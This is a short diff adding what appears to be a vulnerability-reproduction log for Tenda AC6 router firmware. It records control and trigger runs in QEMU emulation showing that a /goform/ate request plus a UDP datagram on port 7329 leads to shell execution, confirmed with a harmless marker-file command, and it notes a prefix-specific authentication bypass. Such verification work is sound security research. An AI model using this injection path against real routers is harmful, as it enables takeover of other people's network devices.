@@ -1,0 +1,11 @@
+Tenda AC6 V15.03.05.16 - /goform/ate -> UDP/7329 wlctrl set -> system()
+Local QEMU MIPS user-mode chroot, vendor httpd + libcommon.
+
+control  no /goform/ate request        -> 7329 closed, payload not executed (8/8)
+control  ATE started, no datagram      -> no marker, httpd alive
+control  GET /goform/AdvGetLanIp no cookie -> 302 (bypass is prefix-specific)
+trigger  GET /goform/ate + UDP payload -> reply "success"
+         qemu -strace: execve("/bin/sh", {"sh","-c","touch /tmp/ac6-ate-marker"})
+         marker created, httpd alive (6/6)
+
+Boundary: local emulation only; no physical device, no WAN-side test.
